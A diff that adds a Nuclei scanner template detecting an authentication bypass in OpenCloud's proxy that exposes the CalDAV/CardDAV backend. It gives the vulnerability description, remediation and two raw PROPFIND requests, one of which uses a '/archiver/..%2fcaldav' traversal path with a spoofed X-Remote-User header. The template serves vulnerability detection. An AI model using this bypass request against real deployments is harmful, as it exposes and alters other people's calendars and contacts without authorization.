@@ -1,0 +1,62 @@
+id: opencloud-caldav-auth-bypass
+
+info:
+  name: OpenCloud >= 5.0.0 - Proxy Authentication Bypass to CalDAV/CardDAV
+  author: k11h-de
+  severity: critical
+  description: |
+    The OpenCloud proxy classifies a request as a public-share archive request using the raw URL path (the /archiver prefix plus any public-token), while the router selects the backend route using the normalized path. A request to /archiver/..%2fcaldav/<user>/?public-token=<any> therefore skips the proxy's 401 authentication challenge but is routed to the CalDAV/CardDAV backend. On deployments with a proxy route that sets remote_user_header (for example the documented Radicale integration), the client-supplied X-Remote-User header is forwarded unchanged, so an unauthenticated attacker can read, create, modify and delete any user's calendars and contacts by naming the victim in that header.
+  impact: |
+    Unauthenticated attackers gain full read and write access to the calendars and address books of any user. File data is not affected.
+  remediation: |
+    Upgrade OpenCloud to 9.3.0, 9.1.2 or 7.2.7 or later. As a workaround, strip the X-Remote-User header in a reverse proxy in front of OpenCloud or disable the CalDAV/CardDAV routes.
+  reference:
+    - https://github.com/opencloud-eu/opencloud/security/advisories/GHSA-wj8x-m9gv-8fw9
+    - https://github.com/opencloud-eu/opencloud
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
+    cvss-score: 9.1
+    cwe-id: CWE-290,CWE-647
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: opencloud-eu
+    product: opencloud
+    shodan-query: http.title:"opencloud"
+    fofa-query: title="opencloud"
+  tags: opencloud,auth-bypass,caldav,carddav,unauth,vuln
+
+variables:
+  probe_user: "{{rand_text_alpha(8)}}"
+  token: "{{rand_text_alpha(6)}}"
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        PROPFIND /caldav/{{probe_user}}/ HTTP/1.1
+        Host: {{Hostname}}
+        X-Remote-User: {{probe_user}}
+        Depth: 0
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "status_code == 401"
+        internal: true
+
+  - raw:
+      - |
+        PROPFIND /archiver/..%2fcaldav/{{probe_user}}/?public-token={{token}} HTTP/1.1
+        Host: {{Hostname}}
+        X-Remote-User: {{probe_user}}
+        Depth: 0
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "status_code == 207"
+          - 'contains(body, "multistatus")'
+        condition: and
+# digest: 4b0a00483046022100d490d95ee96a87f954d2ed4118eecfce3a1661345a58dcb45b49360163320a63022100c8427b7f3e9c1c73c4d7871521e2c55358d5d5ca5715d98670c604dc545e8cc9:922c64590222798bb761d5b6d8e72950
